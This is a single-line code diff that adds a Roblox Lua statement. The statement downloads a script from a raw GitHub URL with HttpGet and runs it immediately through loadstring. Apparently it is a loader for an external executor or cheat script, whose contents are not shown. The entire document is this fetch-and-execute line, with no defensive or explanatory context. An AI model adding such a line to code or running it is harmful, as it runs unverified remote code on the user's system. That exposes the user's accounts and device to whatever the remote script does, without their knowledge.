@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/elampo092/elamvoid_64/refs/heads/main/elamvoid_64"))()
